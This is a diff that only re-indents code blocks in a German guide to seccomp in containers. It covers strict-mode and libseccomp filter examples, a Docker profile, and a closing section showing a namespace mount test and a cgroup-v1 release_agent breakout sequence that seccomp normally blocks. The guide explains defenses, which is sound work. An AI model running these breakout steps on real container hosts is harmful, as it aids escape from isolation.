@@ -28,11 +28,11 @@ Zwei Beispiele auf niedriger Ebene sind nützlich, weil sie den Mechanismus konk
 #include <unistd.h>
 
 int main(void) {
-int output = open("output.txt", O_WRONLY);
-const char *val = "test";
-prctl(PR_SET_SECCOMP, SECCOMP_MODE_STRICT);
-write(output, val, strlen(val) + 1);
-open("output.txt", O_RDONLY);
+  int output = open("output.txt", O_WRONLY);
+  const char *val = "test";
+  prctl(PR_SET_SECCOMP, SECCOMP_MODE_STRICT);
+  write(output, val, strlen(val) + 1);
+  open("output.txt", O_RDONLY);
 }
 ```
 Das abschließende `open` führt dazu, dass der Prozess beendet wird, da es nicht Teil des minimalen Sets im strict mode ist.
@@ -45,18 +45,18 @@ Ein libseccomp-Filterbeispiel veranschaulicht das moderne policy model deutliche
 #include <unistd.h>
 
 int main(void) {
-scmp_filter_ctx ctx = seccomp_init(SCMP_ACT_KILL);
-seccomp_rule_add(ctx, SCMP_ACT_ALLOW, SCMP_SYS(exit_group), 0);
-seccomp_rule_add(ctx, SCMP_ACT_ERRNO(EBADF), SCMP_SYS(getpid), 0);
-seccomp_rule_add(ctx, SCMP_ACT_ALLOW, SCMP_SYS(brk), 0);
-seccomp_rule_add(ctx, SCMP_ACT_ALLOW, SCMP_SYS(write), 2,
-SCMP_A0(SCMP_CMP_EQ, 1),
-SCMP_A2(SCMP_CMP_LE, 512));
-seccomp_rule_add(ctx, SCMP_ACT_ERRNO(EBADF), SCMP_SYS(write), 1,
-SCMP_A0(SCMP_CMP_NE, 1));
-seccomp_load(ctx);
-seccomp_release(ctx);
-printf("pid=%d\n", getpid());
+  scmp_filter_ctx ctx = seccomp_init(SCMP_ACT_KILL);
+  seccomp_rule_add(ctx, SCMP_ACT_ALLOW, SCMP_SYS(exit_group), 0);
+  seccomp_rule_add(ctx, SCMP_ACT_ERRNO(EBADF), SCMP_SYS(getpid), 0);
+  seccomp_rule_add(ctx, SCMP_ACT_ALLOW, SCMP_SYS(brk), 0);
+  seccomp_rule_add(ctx, SCMP_ACT_ALLOW, SCMP_SYS(write), 2,
+    SCMP_A0(SCMP_CMP_EQ, 1),
+    SCMP_A2(SCMP_CMP_LE, 512));
+  seccomp_rule_add(ctx, SCMP_ACT_ERRNO(EBADF), SCMP_SYS(write), 1,
+    SCMP_A0(SCMP_CMP_NE, 1));
+  seccomp_load(ctx);
+  seccomp_release(ctx);
+  printf("pid=%d\n", getpid());
 }
 ```
 Diese Art von Policy sollten sich die meisten Leser vorstellen, wenn sie an runtime-Seccomp-Profile denken.
@@ -90,13 +90,13 @@ In containerd- und CRI-O-basierten Umgebungen ist der genaue Ablauf stärker ver
 Docker und ähnliche Engines können ein benutzerdefiniertes seccomp-Profil aus JSON laden. Ein minimales Beispiel, das `chmod` verweigert und alles andere erlaubt, sieht folgendermaßen aus:
 ```json
 {
-"defaultAction": "SCMP_ACT_ALLOW",
-"syscalls": [
-{
-"name": "chmod",
-"action": "SCMP_ACT_ERRNO"
-}
-]
+  "defaultAction": "SCMP_ACT_ALLOW",
+  "syscalls": [
+    {
+      "name": "chmod",
+      "action": "SCMP_ACT_ERRNO"
+    }
+  ]
 }
 ```
 Angewendet mit:
@@ -143,10 +143,10 @@ grep Seccomp /proc/self/status
 capsh --print | grep cap_sys_admin
 mkdir -p /tmp/nsroot
 unshare -m sh -c '
-mount -t tmpfs tmpfs /tmp/nsroot &&
-mkdir -p /tmp/nsroot/proc &&
-mount -t proc proc /tmp/nsroot/proc &&
-mount | grep /tmp/nsroot
+  mount -t tmpfs tmpfs /tmp/nsroot &&
+  mkdir -p /tmp/nsroot/proc &&
+  mount -t proc proc /tmp/nsroot/proc &&
+  mount | grep /tmp/nsroot
 '
 ```
 An sich ist dies noch kein Host-Escape, aber es zeigt, dass seccomp die Barriere war, die eine Exploitation im Zusammenhang mit Mounts verhindert hat.
@@ -158,12 +158,12 @@ Wenn seccomp deaktiviert ist und der Container cgroup-v1-Hierarchien mounten kan
 grep Seccomp /proc/self/status
 mount | grep cgroup
 unshare -UrCm sh -c '
-mkdir /tmp/c
-mount -t cgroup -o memory none /tmp/c
-echo 1 > /tmp/c/notify_on_release
-echo /proc/self/exe > /tmp/c/release_agent
-(sleep 1; echo 0 > /tmp/c/cgroup.procs) &
-while true; do sleep 1; done
+  mkdir /tmp/c
+  mount -t cgroup -o memory none /tmp/c
+  echo 1 > /tmp/c/notify_on_release
+  echo /proc/self/exe > /tmp/c/release_agent
+  (sleep 1; echo 0 > /tmp/c/cgroup.procs) &
+  while true; do sleep 1; done
 '
 ```
 Dies ist kein ausschließlich auf seccomp beschränkter Exploit. Der Punkt ist, dass syscall-intensive Breakout-Ketten, die zuvor blockiert wurden, möglicherweise genau wie beschrieben funktionieren, sobald seccomp auf unconfined gesetzt ist.
